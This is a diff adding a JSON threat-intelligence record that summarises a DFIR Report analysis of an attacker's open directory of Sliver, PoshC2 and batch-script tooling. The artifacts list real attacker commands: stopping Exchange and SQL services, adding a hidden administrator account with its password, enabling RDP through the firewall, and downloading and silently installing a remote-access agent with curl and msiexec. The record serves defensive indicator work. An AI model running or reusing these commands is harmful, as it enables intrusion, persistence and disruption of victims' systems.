@@ -1,0 +1,149 @@
+{
+ "id": "2024-08-12-dfir-report-threat-actors-toolkit-leveraging-sliver-poshc2-batch",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Threat Actors' Toolkit: Leveraging Sliver, PoshC2 & Batch Scripts",
+ "url": "https://thedfirreport.com/2024/08/12/threat-actors-toolkit-leveraging-sliver-poshc2-batch-scripts/",
+ "published": "2024-08-12",
+ "summary": "Key Takeaways The DFIR Report Services Contact us today for pricing or a demo! Table of Contents: Summary Analysts Adversary Infrastructure Capability Victim Indicators Summary In this report, we delve into an open directory on 94.198.53.143, first observed on December 10, 2023, during our intelligence collection process. Prior to the open directory appearing, this address had […]",
+ "techniques": [
+  "T1546.008",
+  "T1531",
+  "T1071",
+  "T1573.002",
+  "T1070.001",
+  "T1140",
+  "T1562.001",
+  "T1562.002",
+  "T1573",
+  "T1490",
+  "T1112",
+  "T1059.001",
+  "T1090",
+  "T1059.006",
+  "T1547.001",
+  "T1219",
+  "T1489",
+  "T1033",
+  "T1071.001",
+  "T1059.003"
+ ],
+ "cves": [
+  "CVE-2023-34758"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop MSExchangeDelivery",
+   "program": "net.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc config MSExchangeDelivery start= disabled",
+   "program": "sc.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill -f -im sqlbrowser.exe",
+   "program": "taskkill.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill -f -im sqlwriter.exe",
+   "program": "taskkill.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill -f -im sqlservr.exe",
+   "program": "taskkill.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill -f -im msmdsrv.exe",
+   "program": "taskkill.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill -f -im MsDtsSrvr.exe",
+   "program": "taskkill.exe",
+   "section": "disable.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc.exe config Dnscache start= auto",
+   "program": "sc.exe",
+   "section": "ON.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc.exe config upnphost start= auto",
+   "program": "sc.exe",
+   "section": "ON.bat"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user WDAGUtilltyAccount Ujmqaz5055 /add",
+   "program": "net.exe",
+   "section": "poshc2+user.txt"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrators WDAGUtilltyAccount /add",
+   "program": "net.exe",
+   "section": "poshc2+user.txt"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f",
+   "program": "reg.exe",
+   "section": "poshc2+user.txt"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "netsh advfirewall firewall add rule name=\"allow RemoteDesktop\" dir=in protocol=TCP localport=3389 action=allow",
+   "program": "netsh.exe",
+   "section": "poshc2+user.txt"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -o setup.msi \"https://HelpdeskSupport613811560.servicedesk.atera.com/GetAgent/Msi/?customerId=1&integratorLogin=datilragna@gmail.com&accountId=<redacted>\" && msiexec /i setup.msi /qn IntegratorLogin=datilragna@gmail.com CompanyId=1 AccountId=<redacted>",
+   "program": "curl.exe",
+   "truncated": true,
+   "section": "poshc2+user.txt"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "section": "VmManagedSetup.exe"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "TASKKILL /F /FI \"PID ge 1000\" /FI \"WINDOWTITLE ne untitle*\"",
+   "program": "taskkill.exe",
+   "section": "z.bat"
+  }
+ ]
+}
